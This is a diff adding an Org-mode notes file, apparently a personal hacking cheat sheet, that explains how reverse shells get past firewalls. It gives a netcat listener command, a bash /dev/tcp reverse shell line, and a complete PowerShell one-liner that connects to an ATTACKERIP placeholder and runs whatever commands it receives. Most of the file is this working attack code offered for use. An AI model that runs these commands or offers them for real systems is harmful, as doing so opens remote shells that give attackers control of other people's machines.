@@ -1,0 +1,40 @@
+  A firewall rule may prevent us from connecting directly to a
+  system. However, firewall rules typically allow us to connect to
+  whatever server that we may want. A reverse shell will connect to a
+  control server of ours and allow us to enter whatever commands we
+  may want (running under the user that executes the shell of course).
+
+** Net Cat
+   A very simple way to create a listener is with NetCat. The
+   following command will create a listener on port 4449
+
+   #+BEGIN_SRC bash
+   nc -lvp 4449
+   #+END_SRC
+
+** Bash Reverse Shell Client
+   The client, being our target machine, will connect to our net cat
+   listener. The following is a basic bash reverse shell:
+
+   #+BEGIN_SRC bash
+   /bin/bash -i >& /dev/tcp/SERVER/PORT 0>&1
+   #+END_SRC
+
+   Where SERVER is our control server and PORT is our target port.
+
+** Powershell Reverse Shell Client
+   Running the following from a command prompt will create a TCP
+   client that connects to our server. Just change the ATTACKERIP and
+   ATTACKERPORT:
+   
+   #+BEGIN_SRC powershell
+   powershell -c "$client = New-Object
+   System.Net.Sockets.TCPClient('ATTACKERIP',ATTACKERPORT); $stream =
+   $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i =
+   $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object
+   -TypeName
+   System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex
+   $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' +
+   (pwd).Path + '> ';$sendbyte =
+   ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+   #+END_SRC
